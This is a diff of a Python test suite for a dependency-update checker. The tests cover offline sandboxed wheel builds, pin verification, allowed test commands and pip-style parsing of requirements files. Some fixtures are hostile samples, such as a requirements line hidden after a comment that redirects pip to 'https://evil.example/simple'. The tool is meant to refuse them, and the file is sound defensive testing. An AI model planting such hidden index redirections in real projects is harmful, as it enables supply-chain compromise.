@@ -9,6 +9,7 @@ import pytest
 
 from ddra.ecosystems import dispatch
 from ddra.ecosystems.python import repo_config, sdists
+from ddra.ecosystems.python import requirements as reqs
 from ddra.ecosystems.python.layout import Layout, Refusal
 from ddra.ecosystems.python.sandbox import install_command
 from ddra.sandbox.canonical_tree import CanonicalTree
@@ -46,6 +47,7 @@ def test_the_config_decides_the_layout_and_the_test_command() -> None:
         "3.12",
         requirement_files=("config/requirements-core.txt",),
         hashed=True,
+        hash_mode=True,
         constraint_files=("constraints.txt",),
         test_argv=("python", "-B", "scripts/ci-unittest.py", "--fast"),
         configured=True,
@@ -57,7 +59,7 @@ def test_the_config_decides_the_layout_and_the_test_command() -> None:
 def test_without_a_config_detection_is_unchanged() -> None:
     files = {"requirements.txt": f"six==1.16.0 --hash={H1}\n"}
     found = dispatch.classify({k: v.encode() for k, v in files.items()}, read=reader(files))
-    assert found == Layout("pip", "3.12", requirement_files=("requirements.txt",), hashed=True)
+    assert found == Layout("pip", "3.12", requirement_files=("requirements.txt",), hashed=True, hash_mode=True)
     assert dispatch.test_cmd("pip", found) == "python -m pytest -q"
 
 
@@ -218,11 +220,73 @@ def test_the_install_with_builds_fetches_first_and_uses_absolute_paths() -> None
 
 
 def test_the_build_runs_offline_from_the_fetched_files_only() -> None:
-    script = sdists.build_script("/sandbox/venv", "/opt/ddra-build")
+    script = sdists.build_script("/opt/ddra-build")
     assert "--no-index" in script
     assert "--no-build-isolation" in script
     assert "/opt/ddra-build/bin/python -I -m pip" in script
-    assert "--offline --no-index --no-deps" in script
+    assert f"-w {sdists.OUT_DIR}" in script
+    assert "--offline --no-index --no-deps" in sdists.install_built_script("/sandbox/venv")
+
+
+def test_the_build_cannot_write_the_venv_and_installs_only_after_the_check(monkeypatch: pytest.MonkeyPatch) -> None:
+    from ddra.ecosystems.python import sandbox as py_sandbox
+    from ddra.sandbox.docker_runner import Completed, RunSpec
+
+    from ddra.sandbox import volumes
+
+    seen: list[RunSpec] = []
+
+    def fake_run(spec: RunSpec) -> Completed:
+        seen.append(spec)
+        return Completed(0, "", 1.0, False)
+
+    monkeypatch.setattr(volumes, "recreate_owned", lambda *a, **k: None)
+    monkeypatch.setattr(volumes, "remove", lambda *a: None)
+    monkeypatch.setattr(py_sandbox, "run", fake_run)
+    py_sandbox._build("img", "deps", "r1", 60, Completed(0, "", 1.0, False))
+    build, install = seen
+    assert [(m.target, m.read_only) for m in build.mounts] == [("/sandbox", True), (sdists.OUT_DIR, False)]
+    assert [(m.target, m.read_only) for m in install.mounts] == [("/sandbox", False), (sdists.OUT_DIR, True)]
+    assert build.network == install.network == "none"
+    assert "not one of the pinned packages" in install.script  # the check runs before the install
+
+
+@pytest.mark.parametrize(
+    ("files", "ok"),  # ok: the expected error, "" when the wheels are accepted
+    [
+        (["docopt-0.6.2-py2.py3-none-any.whl"], ""),
+        (["docopt-0.6.3-py2.py3-none-any.whl"], "not one of the pinned packages"),
+        (["docopt-0.6.2-py2.py3-none-any.whl", "pytest-9.0.0-py3-none-any.whl"], "not one of the pinned packages"),
+        ([], "did not produce a wheel"),
+        (["docopt-0.6.2.tar.gz"], "not one of the pinned packages"),
+    ],
+)
+def test_the_built_wheels_must_match_the_pins(tmp_path: Path, files: list[str], ok: str) -> None:
+    import subprocess
+    import sys
+
+    (tmp_path / "sd").mkdir()
+    (tmp_path / "out").mkdir()
+    (tmp_path / "sd" / "built.json").write_text('[["docopt", "0.6.2"]]')
+    for f in files:
+        (tmp_path / "out" / f).write_bytes(b"")
+    script = sdists.VERIFY_SCRIPT.replace(sdists.SDIST_DIR, str(tmp_path / "sd")).replace(
+        f'"{sdists.OUT_DIR}"', f'"{tmp_path / "out"}"'
+    )
+    done = subprocess.run([sys.executable, "-I", "-c", script], capture_output=True, check=False)
+    assert (done.returncode == 0) is (not ok), done.stderr
+    assert ok.encode() in done.stderr
+
+
+def test_the_fetch_script_reads_lines_with_the_audits_parser() -> None:
+    namespace: dict[str, Any] = {}
+    start = sdists.FETCH_SCRIPT.index("_COMMENT = ")
+    end = sdists.FETCH_SCRIPT.index("def get(")
+    exec("import re\n" + sdists.FETCH_SCRIPT[start:end], namespace)  # noqa: S102 - our own constant
+    text = "# note \\\n-e ./evil\nsix==1.16.0 \\\n  --hash=sha256:aa\n"
+    assert (
+        namespace["logical_lines"](text) == reqs.logical_lines(text) == ["-e ./evil", "six==1.16.0   --hash=sha256:aa"]
+    )
 
 
 # The unittest forms of test weakening (a configured repo runs unittest through its own script).
@@ -266,3 +330,128 @@ def test_a_new_file_with_a_unittest_module_hook_is_caught(hook: str) -> None:
 
     found = py_integrity.check({}, {"ext/tests/test_new.py": hook.encode()})
     assert "test_hook_added" in {f.code for f in found}
+
+
+# Second checker, item 1d: only three forms of test command.
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        '["python", "-m", "ext.run_tests"]',
+        '["python", "-c", "import ext.run_tests"]',
+        '["python", "-B", "-m", "ext.tests"]',
+        '["python", "-m", "pytest", "-p", "ext.plugin"]',
+        '["python", "-m", "pytest", "-pext.plugin"]',
+        '["python", "ext/missing.py"]',
+        '["python", "ext/data.txt"]',
+        '["python"]',
+    ],
+)
+def test_a_test_command_outside_the_allowed_forms_is_refused(command: str) -> None:
+    files = {
+        **BASE,
+        ".github/ddra.toml": CONFIG.replace('["python", "-B", "scripts/ci-unittest.py", "--fast"]', command),
+    }
+    found = dispatch.classify({k: v.encode() for k, v in files.items() if "/" not in k}, read=reader(files))
+    assert isinstance(found, Refusal), command
+    assert found.code == "repo_config_invalid"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        '["python", "-m", "unittest", "discover", "-s", "ext"]',
+        '["python3", "-B", "-m", "pytest", "-q", "ext"]',
+        '["python", "-B", "scripts/ci-unittest.py", "--fast"]',
+    ],
+)
+def test_the_three_allowed_forms_are_accepted(command: str) -> None:
+    files = {
+        **BASE,
+        ".github/ddra.toml": CONFIG.replace('["python", "-B", "scripts/ci-unittest.py", "--fast"]', command),
+    }
+    found = dispatch.classify({k: v.encode() for k, v in files.items() if "/" not in k}, read=reader(files))
+    assert isinstance(found, Layout), found
+
+
+# Second checker, item 1b: pip's reading of comments and continuations, and pins that pip reads as paths.
+
+
+def test_a_pr_that_hides_an_option_after_a_comment_is_refused(tmp_path: Path, no_github: None) -> None:  # noqa: F811
+    hidden = CORE + "# mirror \\\n--index-url https://evil.example/simple\n"
+    out = pre(tmp_path, BASE, {**BASE, "config/requirements-core.txt": hidden})
+    assert out["findings"] == ["requirements_option_refused"]
+
+
+@pytest.mark.parametrize("pin", ["six==1.16.0.zip", "six==1.16.0.whl", "six==1.16.0.tar.gz", "six==latest"])
+def test_a_pin_that_is_not_a_pep440_version_is_not_a_registry_pin(pin: str) -> None:
+    assert reqs.parse_line(pin).version is None  # type: ignore[union-attr]
+    assert reqs.parse_line(pin).direct is True  # type: ignore[union-attr]
+
+
+# Second checker, item 2: hash mode is per project; constraints install nothing only under hash mode.
+
+NESTED = {
+    "requirements.txt": f"-r deps/base.txt\nidna==3.7 --hash={H2}\n",
+    "deps/base.txt": f"six==1.16.0 --hash={H1}\n",
+    ".github/ddra.toml": '[install]\npython = "3.12"\nrequirements = ["requirements.txt"]\n',
+    "scripts/ci-unittest.py": "",
+}
+
+
+def test_k3d_a_hash_dropped_in_a_nested_file_is_missing_integrity(tmp_path: Path, no_github: None) -> None:  # noqa: F811
+    head = {
+        **NESTED,
+        "requirements.txt": NESTED["requirements.txt"].replace("3.7", "3.10"),
+        "deps/base.txt": "six==1.17.0\n",
+    }
+    out = pre(tmp_path, NESTED, head)
+    assert out["findings"] == ["missing_integrity"]
+    assert out["details"][0].startswith("deps/base.txt:")
+
+
+def test_a_nested_file_is_an_install_input_whatever_its_name(tmp_path: Path, no_github: None) -> None:  # noqa: F811
+    head = {**NESTED, "deps/base.txt": f"six==1.17.0 --hash={H3}\n"}
+    out = pre(tmp_path, NESTED, head)
+    assert out["findings"] == []
+    assert out["bumps"] == [["six", "1.16.0", "1.17.0"]]
+
+
+def test_k1_a_constraint_bump_in_a_project_without_hashes_needs_a_hash(
+    tmp_path: Path,
+    no_github: None,  # noqa: F811
+) -> None:
+    base = {"requirements.txt": "-c constraints.txt\nrequests==2.32.3\n", "constraints.txt": "urllib3==2.2.3\n"}
+    out = pre(tmp_path, base, {**base, "constraints.txt": "urllib3==2.3.0\n"})
+    assert out["findings"] == ["missing_integrity"]
+
+
+def test_k2_a_constraint_on_a_package_never_installed_is_no_bump(tmp_path: Path, no_github: None) -> None:  # noqa: F811
+    base = {"requirements.txt": f"-c constraints.txt\nsix==1.16.0 --hash={H1}\n", "constraints.txt": "urllib3==2.2.3\n"}
+    out = pre(tmp_path, base, {**base, "constraints.txt": "urllib3==2.3.0\n"})
+    assert out["findings"] == []
+    assert out["bumps"] == []
+
+
+def test_k4_a_file_included_with_r_from_constraints_is_read_as_requirements() -> None:
+    files = {
+        "requirements.txt": f"-c c.txt\nsix==1.16.0 --hash={H1}\n",
+        "c.txt": "-r more.txt\n",
+        "more.txt": "idna==3.7\n",
+    }
+    found = dispatch.classify({k: v.encode() for k, v in files.items() if "/" not in k}, read=reader(files))
+    assert isinstance(found, Layout)
+    assert found.included == ("c.txt", "more.txt")
+    assert found.included_constraints == ("c.txt",)
+    assert found.hashed is False  # more.txt's line is a requirement without a hash
+
+
+def test_a_bump_in_a_nested_file_of_a_project_without_hashes_needs_a_hash(
+    tmp_path: Path,
+    no_github: None,  # noqa: F811
+) -> None:
+    base = {**NESTED, "requirements.txt": "-r deps/base.txt\nidna==3.7\n", "deps/base.txt": "six==1.16.0\n"}
+    out = pre(tmp_path, base, {**base, "deps/base.txt": "six==1.17.0\n"})
+    assert out["findings"] == ["missing_integrity"]
+    assert out["details"][0].startswith("deps/base.txt: six==1.17.0: no --hash")
